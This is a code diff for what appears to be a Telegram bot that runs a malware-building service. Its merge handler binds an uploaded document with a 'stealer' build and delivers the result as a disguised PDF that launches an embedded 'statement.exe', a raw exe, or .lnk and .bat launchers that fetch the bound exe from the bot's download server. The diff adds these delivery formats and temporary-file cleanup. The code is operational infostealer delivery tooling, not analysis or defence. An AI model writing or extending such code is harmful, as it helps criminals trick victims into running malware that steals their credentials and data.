@@ -2,6 +2,8 @@ from __future__ import annotations
 
 import html
 import re
+import secrets
+import shutil
 from pathlib import Path
 
 from aiogram import F, Router
@@ -14,6 +16,7 @@ from aiogram.types import CallbackQuery, FSInputFile, Message
 from bot import keyboards, texts, ui
 from bot.config import Settings
 from bot.db import Database
+from bot.services import carrier, netcheck
 from bot.services.binder import BinderError, bind
 from bot.services.builder import human_size
 from bot.services.pdf_payload import write_pdf
@@ -24,11 +27,17 @@ router = Router(name="merge")
 # A local Bot API server raises that ceiling to 2 GB.
 MAX_HOST_BYTES = 20 * 1024 * 1024
 
+# Output formats: the bound exe as-is, the Acrobat PDF wrapper, or a launcher
+# that fetches the bound exe from /dl/<id> like a regular build carrier.
+MERGE_FORMATS: tuple[str, ...] = ("pdf", "exe", "lnk", "bat")
+
 
 def _host_limit(settings: Settings) -> int:
     if settings.bot_api_base:
         return 1900 * 1024 * 1024
     return MAX_HOST_BYTES
+
+
 UNSAFE = re.compile(r"[^0-9A-Za-zА-Яа-яЁё _.-]+")
 
 
@@ -40,6 +49,7 @@ def _safe_stem(name: str) -> str:
 class MergeStates(StatesGroup):
     file = State()
     pick = State()
+    fmt = State()
 
 
 class PdfDocument(Filter):
@@ -76,7 +86,11 @@ async def ask_file(call: CallbackQuery, state: FSMContext) -> None:
 
 @router.callback_query(F.data == "merge:cancel")
 async def cancel_merge(call: CallbackQuery, state: FSMContext) -> None:
+    data = await state.get_data()
+    host_path = data.get("host_path")
     await state.clear()
+    if host_path:
+        Path(host_path).unlink(missing_ok=True)
     await ui.show(call.message, texts.CANCELLED, keyboards.back_menu())
     await call.answer()
 
@@ -88,7 +102,7 @@ async def _receive_host(
 
     Shared by every way a file can arrive: in the merge state, as a replacement
     while the picker is open, or as a PDF dropped on the bot straight from the
-    main menu, so all of them end at the same two steps."""
+    main menu, so all of them end at the same steps."""
     document = message.document
     if document is None:  # the filter guarantees it; the type checker does not
         await message.answer(texts.MERGE_BAD_FILE)
@@ -103,14 +117,19 @@ async def _receive_host(
         )
         return
 
+    old = (await state.get_data()).get("host_path")
     builds = await db.list_builds(message.from_user.id, 20)
     if not builds:
         await state.clear()
+        if old:
+            Path(old).unlink(missing_ok=True)
         await message.answer(texts.MERGE_NO_BUILDS, reply_markup=keyboards.back_menu())
         return
 
     if not settings.stub_exe.exists():
         await state.clear()
+        if old:
+            Path(old).unlink(missing_ok=True)
         await message.answer(texts.MERGE_NO_STUB, reply_markup=keyboards.back_menu())
         return
 
@@ -126,6 +145,11 @@ async def _receive_host(
             )
         )
         return
+
+    # A second file sent while the picker is open replaces the draft; drop the
+    # previous host copy now that the new one is on disk.
+    if old and Path(old) != target:
+        Path(old).unlink(missing_ok=True)
 
     host_name = _host_name(document)
     await state.update_data(host_path=str(target), host_name=host_name)
@@ -152,8 +176,15 @@ async def receive_file(
 async def replace_file(
     message: Message, state: FSMContext, db: Database, settings: Settings
 ) -> None:
-    # A second PDF while the picker is still open swaps the outside file
+    # A second document while the picker is still open swaps the outside file
     # instead of forcing the user back through the menu.
+    await _receive_host(message, state, db, settings)
+
+
+@router.message(MergeStates.fmt, F.document)
+async def replace_file_fmt(
+    message: Message, state: FSMContext, db: Database, settings: Settings
+) -> None:
     await _receive_host(message, state, db, settings)
 
 
@@ -177,17 +208,51 @@ async def reject_pick(message: Message) -> None:
     await message.answer(texts.MERGE_BAD_SELECT)
 
 
+@router.message(MergeStates.fmt)
+async def reject_fmt(message: Message) -> None:
+    await message.answer(texts.MERGE_BAD_FORMAT)
+
+
 @router.callback_query(MergeStates.pick, F.data.startswith("merge:pick:"))
-async def do_merge(
-    call: CallbackQuery, state: FSMContext, db: Database, settings: Settings
+async def pick_build(
+    call: CallbackQuery, state: FSMContext, db: Database
 ) -> None:
-    build_id = call.data.split(":", 2)[2]
+    build_id = (call.data or "").split(":", 2)[2]
     build = await db.get_build(build_id)
     if build is None or int(build["owner"]) != call.from_user.id:
         await call.answer(texts.MERGE_NOT_FOUND, show_alert=True)
         return
 
     data = await state.get_data()
+    host_name = data.get("host_name", "document.bin")
+    await state.update_data(merge_build=build_id, merge_build_name=build["name"])
+    await state.set_state(MergeStates.fmt)
+    await ui.show(
+        call.message,
+        texts.MERGE_ASK_FORMAT.format(
+            name=html.escape(host_name), build=html.escape(build["name"])
+        ),
+        keyboards.merge_formats(),
+    )
+    await call.answer()
+
+
+@router.callback_query(MergeStates.fmt, F.data.startswith("merge:fmt:"))
+async def do_merge(
+    call: CallbackQuery, state: FSMContext, db: Database, settings: Settings
+) -> None:
+    fmt = (call.data or "").split(":", 2)[2].strip().lower()
+    if fmt not in MERGE_FORMATS:
+        await call.answer(texts.MERGE_BAD_FORMAT, show_alert=True)
+        return
+
+    data = await state.get_data()
+    build_id = data.get("merge_build") or ""
+    build = await db.get_build(build_id) if build_id else None
+    if build is None or int(build["owner"]) != call.from_user.id:
+        await call.answer(texts.MERGE_NOT_FOUND, show_alert=True)
+        return
+
     host_path = data.get("host_path")
     host_name = data.get("host_name", "document.bin")
 
@@ -204,26 +269,52 @@ async def do_merge(
 
     await ui.show(call.message, texts.MERGE_WORK)
 
-    # The bound exe is an intermediate: it is wrapped into a PDF and removed, so
-    # the file the operator gets (and the only artifact left on disk) is a PDF.
-    bound = settings.work_dir / f"bound_{build_id}_{_safe_stem(host_name)}.exe"
-    output = settings.builds_dir / f"bound_{build_id}_{_safe_stem(host_name)}.pdf"
+    stem = _safe_stem(host_name)
+    base_name = f"bound_{build_id}_{stem}"
+    work_bound = settings.work_dir / f"{base_name}.exe"
+    output = settings.builds_dir / f"{base_name}.{fmt}"
+    download_exe: Path | None = None
     try:
         bind(
             settings,
             host_file=Path(host_path).read_bytes(),
             host_name=host_name,
             stealer=stealer,
-            output=bound,
+            output=work_bound,
         )
-        write_pdf(
-            bound,
-            output,
-            embedded_name="statement.exe",
-            title=Path(host_name).stem or "document",
-        )
+        if fmt == "pdf":
+            # The Acrobat wrapper carries the bound exe and launches it; the
+            # intermediate PE is removed in `finally`.
+            write_pdf(
+                work_bound,
+                output,
+                embedded_name="statement.exe",
+                title=Path(host_name).stem or "document",
+            )
+        elif fmt == "exe":
+            output.parent.mkdir(parents=True, exist_ok=True)
+            shutil.move(str(work_bound), str(output))
+        else:
+            # LNK/BAT fetch the bound exe from /dl/<id>, so the PE stays in
+            # builds_dir under a hex id the download route accepts.
+            download_id = secrets.token_hex(8)
+            download_exe = settings.builds_dir / f"{download_id}.exe"
+            download_exe.parent.mkdir(parents=True, exist_ok=True)
+            shutil.move(str(work_bound), str(download_exe))
+            endpoint = netcheck.preferred(settings)
+            url = carrier.download_url(endpoint, download_id)
+            title = Path(host_name).stem or "document"
+            if fmt == "lnk":
+                if not carrier.create_lnk(
+                    download_exe, output, description=title, download_url=url
+                ):
+                    raise BinderError("failed to create .lnk shortcut")
+            else:
+                carrier.create_bat(download_exe, output, download_url=url)
     except (BinderError, OSError, ValueError) as exc:
         output.unlink(missing_ok=True)
+        if download_exe is not None:
+            download_exe.unlink(missing_ok=True)
         await state.clear()
         await ui.show(
             call.message,
@@ -233,12 +324,17 @@ async def do_merge(
         await call.answer()
         return
     finally:
-        bound.unlink(missing_ok=True)
+        work_bound.unlink(missing_ok=True)
         Path(host_path).unlink(missing_ok=True)
 
     size = output.stat().st_size
     await db.add_log(
-        "merge", build_id, "", "", f"{host_name} -> {output.name}", owner=call.from_user.id
+        "merge",
+        build_id,
+        "",
+        "",
+        f"{host_name} -> {output.name} ({fmt})",
+        owner=call.from_user.id,
     )
 
     await state.clear()
@@ -248,6 +344,7 @@ async def do_merge(
         caption=texts.MERGE_DONE.format(
             name=html.escape(host_name),
             build=html.escape(build["name"]),
+            fmt=fmt.upper(),
             size=human_size(size),
         ),
         reply_markup=keyboards.back_menu(),
